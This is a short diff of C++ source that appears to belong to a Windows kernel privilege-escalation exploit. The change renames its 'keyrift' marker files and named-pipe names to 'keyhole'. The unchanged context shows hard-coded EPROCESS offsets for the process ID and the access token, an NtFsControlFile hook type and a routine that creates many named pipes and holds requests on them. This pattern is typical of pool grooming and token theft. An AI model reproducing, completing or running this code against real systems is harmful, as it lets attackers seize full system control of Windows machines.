@@ -47,9 +47,9 @@ constexpr std::uint64_t kEprocessUniqueProcessIdWindow = 0x1c8u;
 constexpr std::uint64_t kEprocessTokenOffset = 0x248u;
 constexpr NTSTATUS kStatusPending = static_cast<NTSTATUS>(0x00000103L);
 // Run from a task-owned working directory; outputs stay within that directory.
-constexpr wchar_t kPostChainReadyPath[] = L"keyrift-ready.txt";
-constexpr wchar_t kPostChainReleasePath[] = L"keyrift-release.txt";
-constexpr wchar_t kResultPath[] = L"keyrift-result.txt";
+constexpr wchar_t kPostChainReadyPath[] = L"keyhole-ready.txt";
+constexpr wchar_t kPostChainReleasePath[] = L"keyhole-release.txt";
+constexpr wchar_t kResultPath[] = L"keyhole-result.txt";
 
 using NtFsControlFileType = NTSTATUS(NTAPI *)(HANDLE, HANDLE, PIO_APC_ROUTINE,
                                               PVOID, PIO_STATUS_BLOCK, ULONG,
@@ -331,7 +331,7 @@ bool HoldPipeRequest(size_t index, HeldRequest *request) {
     return false;
 
   wchar_t name[160]{};
-  swprintf_s(name, L"\\\\.\\pipe\\KEYRIFT_CAPACITY_1826_%lu_%zu",
+  swprintf_s(name, L"\\\\.\\pipe\\KEYHOLE_CAPACITY_1826_%lu_%zu",
              GetCurrentProcessId(), index);
   request->pipe =
       CreateNamedPipeW(name, PIPE_ACCESS_DUPLEX | FILE_FLAG_OVERLAPPED,
